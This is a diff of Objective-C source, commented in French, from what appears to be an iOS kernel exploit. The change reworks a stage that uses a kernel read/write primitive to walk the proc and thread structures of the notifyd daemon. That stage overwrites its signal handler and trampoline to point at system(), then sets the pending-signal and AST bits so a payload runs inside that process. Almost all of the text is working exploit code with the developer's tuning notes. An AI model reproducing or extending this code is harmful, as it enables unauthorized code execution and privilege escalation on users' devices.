@@ -2079,7 +2079,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S42 (v227) : armement de la cible en 17 operations =====
+        // ===== S42 (v228) : armement de la cible, 20 chargements ANE =====
         //
         // v223 a mesure dans NOTRE processus :
         //   * ps_sigact == l'adresse de notre handler (geometrie bonne) ;
@@ -2091,17 +2091,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         //   * notifyd : libres = 2..12, 14..27, 29 ; occupes = 1, 13, 28,
         //     30, 31.  On arme SIGINFO (29), pas SIGUSR2.
         //
-        // v226b a montre que le goulot est le nombre TOTAL de chargements
-        // de programme de l'ANE (~44 par run, dont ~20 pour l'initialisation
-        // du KRW).  Ce bloc tient en 17 operations :
-        //   1  controle du proc (variable d'environnement)
-        //   4  le fil kevent64 (2e de la liste) + son etat + son appel
-        //   2  le cadre (sp, puis NEON + AST en une lecture)
-        //   2  ps_trampact et ps_sigact
-        //   4  la charge utile (motif glob, 4 qwords)
-        //   1  siglist + masque + AST en une lecture
-        //   2  le declencheur (siglist et AST)
-        //   1  le poll de livraison
+        // v227 a montre que regrouper les lectures est une ERREUR : le
+        // transport lit par tranches de 8 a 16 octets et chaque tranche
+        // coute un chargement de programme ANE.  Une lecture de 800 octets
+        // en demandait ~100 (« KBULK WINDOW index=109 »).  On lit donc
+        // 8 octets a chaque offset utile : 20 chargements au total.
         {
             int (^sR)(uint64_t, void *, size_t) = ^int(uint64_t a, void *o,
                                                         size_t n) {
@@ -2211,7 +2205,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 (unsigned long)script.length,
                 werr.localizedDescription ?: @"-"]];
 
-            // ---------- 1) la cible (1 operation) ----------
+            // ---------- 1) la cible ----------
             const char *pidEnv = getenv("KRW_TARGET_PID");
             int tpid = pidEnv ? atoi(pidEnv) : 110;
             const char *procEnv = getenv("KRW_TARGET_PROC");
@@ -2220,21 +2214,20 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             BOOL ok = NO;
             if (procEnv && procEnv[0]) {
                 // l'adresse du proc est stable dans un boot : on la
-                // reutilise, avec un controle (le mot du pid et la tete de
-                // la liste des uthread, qui doit etre un pointeur noyau)
+                // reutilise, avec un controle de 8 octets (la tete de la
+                // liste des uthread doit etre un pointeur noyau)
                 dp = strtoull(procEnv, NULL, 0);
                 ok = safe(dp);
                 if (ok) {
-                    uint64_t hdr[32];
-                    memset(hdr, 0, sizeof(hdr));
-                    if (sR(dp + 0x28, hdr, sizeof(hdr)) != KRWStatusOK) {
+                    uint64_t uthRaw = 0;
+                    if (sR(dp + 0x90, &uthRaw, 8) != KRWStatusOK) {
                         ok = NO;
                     } else {
                         s42++;
-                        uint64_t uth = dec39(hdr[13]);
+                        uint64_t uth = dec39(uthRaw);
                         [self writeRunLog:[NSString stringWithFormat:
-                            @"S42_PROC_ENV proc=%#llx mot+0x28=%#llx "
-                            @"uthlist=%#llx", dp, hdr[0], uth]];
+                            @"S42_PROC_ENV proc=%#llx uthlist=%#llx",
+                            dp, uth]];
                         if (!safe(uth)) ok = NO;
                     }
                 }
@@ -2249,10 +2242,10 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 @"S42_TGT pid=%d ok=%d proc=%#llx sig=%d ops=%d", tpid,
                 ok, dp, sig, s42]];
 
-            // ---------- 2) le fil kevent64 (4 operations) ----------
+            // ---------- 2) le fil kevent64 ----------
             // notifyd a deux fils : le premier dans sigsuspend (410), le
-            // second dans kevent64 (368).  On prend le second directement et
-            // on verifie son etat ET son appel systeme.
+            // second dans kevent64 (368).  On prend le second et on verifie
+            // son etat ET son appel systeme.
             uint64_t bU = 0, bTh = 0, bSaved = 0;
             uint32_t bState = 0;
             int bSys = -999;
@@ -2261,65 +2254,64 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 if (sR(dp + uhead, &headRaw, 8) == KRWStatusOK) {
                     s42++;
                     uint64_t u0 = dec39(headRaw);
-                    uint64_t blk0[8];
-                    memset(blk0, 0, sizeof(blk0));
+                    uint64_t nxRaw = 0;
                     if (safe(u0) && u0 != 0 &&
-                        sR(u0 + 0xf0, blk0, sizeof(blk0)) == KRWStatusOK) {
+                        sR(u0 + 0x118, &nxRaw, 8) == KRWStatusOK) {
                         s42++;
-                        uint64_t u1 = dec39(blk0[5]);
+                        uint64_t u1 = dec39(nxRaw);
                         [self writeRunLog:[NSString stringWithFormat:
                             @"S42_FIL0 u0=%#llx u1=%#llx ops=%d", u0, u1,
                             s42]];
                         if (safe(u1) && u1 != 0 && u1 != u0) {
                             bU = u1;
                             bTh = u1 - 0x5d0;
-                            // l'etat (th+0x1f0) et le pointeur d'etat
-                            // sauvegarde (th+0x108) en une lecture
-                            uint64_t blkT[32];
-                            memset(blkT, 0, sizeof(blkT));
-                            if (sR(bTh + 0x108, blkT, sizeof(blkT)) ==
+                            uint64_t svRaw = 0;
+                            uint32_t stRaw = 0;
+                            if (sR(bTh + 0x108, &svRaw, 8) ==
                                 KRWStatusOK) {
                                 s42++;
-                                bSaved = dec39(blkT[0]);
-                                bState = (uint32_t)(blkT[29] &
+                                bSaved = dec39(svRaw);
+                            }
+                            if (sR(bTh + 0x1f0, &stRaw, 4) ==
+                                KRWStatusOK) {
+                                s42++;
+                                bState = stRaw;
+                            }
+                            // le pc sauvegarde, puis le numero d'appel
+                            // systeme (lecture de NOTRE memoire : gratuit,
+                            // le cache partage est a la meme adresse)
+                            uint64_t pc = 0;
+                            if (safe(bSaved) &&
+                                sR(bSaved + 0x108, &pc, 8) ==
+                                KRWStatusOK) {
+                                s42++;
+                                pc &= 0x7fffffffffULL;
+                                uint64_t w = 0;
+                                vm_size_t got = 0;
+                                if (pc > 16 &&
+                                    vm_read_overwrite(mach_task_self(),
+                                        (vm_address_t)(pc - 8), 8,
+                                        (vm_offset_t)&w, &got) ==
+                                        KERN_SUCCESS) {
+                                    uint32_t w0 =
+                                        (uint32_t)(w & 0xffffffffULL);
+                                    uint32_t w1 =
+                                        (uint32_t)((w >> 32) &
                                                    0xffffffffULL);
-                                // le pc sauvegarde, puis le numero d'appel
-                                // systeme (lecture de NOTRE memoire :
-                                // gratuit, le cache partage est a la meme
-                                // adresse)
-                                uint64_t pc = 0;
-                                if (safe(bSaved) &&
-                                    sR(bSaved + 0x108, &pc, 8) ==
-                                    KRWStatusOK) {
-                                    s42++;
-                                    pc &= 0x7fffffffffULL;
-                                    uint64_t w = 0;
-                                    vm_size_t got = 0;
-                                    if (pc > 16 &&
-                                        vm_read_overwrite(mach_task_self(),
-                                            (vm_address_t)(pc - 8), 8,
-                                            (vm_offset_t)&w, &got) ==
-                                            KERN_SUCCESS) {
-                                        uint32_t w0 = (uint32_t)(w &
-                                            0xffffffffULL);
-                                        uint32_t w1 = (uint32_t)((w >> 32) &
-                                            0xffffffffULL);
-                                        if (w1 == 0xd4001001U) {
-                                            if ((w0 & 0xffe0001f) ==
-                                                0xd2800010) {
-                                                bSys = (int)((w0 >> 5) &
-                                                    0xffff);
-                                            } else if ((w0 & 0xffe0001f) ==
-                                                       0x92800010) {
-                                                bSys =
-                                                    -(((int)((w0 >> 5) &
-                                                       0xffff)) + 1);
-                                            } else {
-                                                bSys = -1;
-                                            }
+                                    if (w1 == 0xd4001001U) {
+                                        if ((w0 & 0xffe0001f) ==
+                                            0xd2800010) {
+                                            bSys = (int)((w0 >> 5) &
+                                                0xffff);
+                                        } else if ((w0 & 0xffe0001f) ==
+                                                   0x92800010) {
+                                            bSys = -(((int)((w0 >> 5) &
+                                                0xffff)) + 1);
                                         } else {
-                                            bSys = -2;
+                                            bSys = -1;
                                         }
+                                    } else {
+                                        bSys = -2;
                                     }
                                 }
                             }
@@ -2337,21 +2329,26 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 [self writeRunLog:@"S42_REJET aucun fil eligible"];
             }
 
-            // ---------- 3) le cadre (2 operations) ----------
+            // ---------- 3) le cadre ----------
             uint64_t bSp = 0, bNeon = 0, bAst = 0;
             uint64_t frameSP = 0, payloadAddr = 0;
             if (canInject) {
-                sR(bSaved + 0x100, &bSp, 8);
-                s42++;
-                // le NEON (th+0x118) et l'AST (th+0x430) en UNE lecture
-                uint64_t blkN[100];
-                memset(blkN, 0, sizeof(blkN));
-                if (sR(bTh + 0x118, blkN, sizeof(blkN)) != KRWStatusOK) {
+                if (sR(bSaved + 0x100, &bSp, 8) != KRWStatusOK) {
                     canInject = NO;
                 } else {
                     s42++;
-                    bNeon = dec39(blkN[0]);
-                    bAst = blkN[99];
+                }
+                uint64_t neonRaw = 0;
+                if (sR(bTh + 0x118, &neonRaw, 8) != KRWStatusOK) {
+                    canInject = NO;
+                } else {
+                    s42++;
+                    bNeon = dec39(neonRaw);
+                }
+                if (sR(bTh + 0x430, &bAst, 8) != KRWStatusOK) {
+                    canInject = NO;
+                } else {
+                    s42++;
                 }
                 bSp &= 0x7fffffffffULL;
                 [self writeRunLog:[NSString stringWithFormat:
@@ -2367,7 +2364,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 }
             }
 
-            // ---------- 4) l'armement (2 + 4 operations) ----------
+            // ---------- 4) l'armement ----------
             uint64_t actAddr = dp + 0x190 + (uint64_t)sig * 8;
             uint64_t trampAddr = dp + 0x190 + 0x100 + (uint64_t)sig * 8;
             void *sy = dlsym(RTLD_DEFAULT, "system");
@@ -2410,33 +2407,35 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 }
             }
 
-            // ---------- 5) le declencheur (1 + 2 operations) ----------
+            // ---------- 5) le declencheur ----------
             if (canInject) {
-                // le siglist (u+0xf0 = th+0x6c0), le masque (th+0x6c8) et
-                // l'AST (th+0x430) en UNE lecture de 0x300 octets
-                uint64_t blkS[96];
-                memset(blkS, 0, sizeof(blkS));
-                if (sR(bTh + 0x430, blkS, sizeof(blkS)) != KRWStatusOK) {
+                uint64_t sigWord = 0;
+                uint64_t maskWord = 0;
+                if (sR(bU + 0xf0, &sigWord, 8) != KRWStatusOK) {
                     canInject = NO;
                 } else {
                     s42++;
-                    uint64_t sigWord = blkS[82];
-                    uint64_t maskWord = blkS[83];
-                    uint64_t astWord = blkS[0];
+                }
+                if (sR(bU + 0xf8, &maskWord, 8) != KRWStatusOK) {
+                    canInject = NO;
+                } else {
+                    s42++;
+                }
+                if (canInject) {
                     uint32_t sl = (uint32_t)((sigWord >> 32) &
                                             0xffffffffULL);
                     uint32_t sm = (uint32_t)((maskWord >> 32) &
                                             0xffffffffULL);
                     [self writeRunLog:[NSString stringWithFormat:
                         @"S42_ETAT siglist=%#x sigmask=%#x ast=%#llx "
-                        @"ops=%d", sl, sm, astWord, s42]];
+                        @"ops=%d", sl, sm, bAst, s42]];
                     // le bit du masque : on l'efface (le fork le fait)
                     if ((sm & bit) != 0) {
                         sW(bU + 0xf8, maskWord & ~bitw);
                         s42++;
                     }
                     int wSig = sW(bU + 0xf0, sigWord | bitw);
-                    int wAst = sW(bTh + 0x430, astWord | (astBSD << 32));
+                    int wAst = sW(bTh + 0x430, bAst | (astBSD << 32));
                     s42 += 2;
                     [self writeRunLog:[NSString stringWithFormat:
                         @"S42_ARME sig=%d ast=%d ops=%d", wSig, wAst,
@@ -2464,13 +2463,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             CFAbsoluteTime tWake = CFAbsoluteTimeGetCurrent();
             int nextPoll = 0;
             while (canInject &&
-                   CFAbsoluteTimeGetCurrent() - tWake < 45.0) {
+                   CFAbsoluteTimeGetCurrent() - tWake < 40.0) {
                 notify_post(wakeNames[wakeIndex++ % wakeCount]);
                 wakePosts++;
                 usleep(250000);
                 double elapsed = CFAbsoluteTimeGetCurrent() - tWake;
-                if (elapsed < (nextPoll + 1) * 5.0) continue;
+                if (elapsed < (nextPoll + 1) * 15.0) continue;
                 nextPoll++;
+                if (nextPoll > 2) break;
                 uint64_t chk = 0;
                 uint32_t sl = 0;
                 int livre = 0;
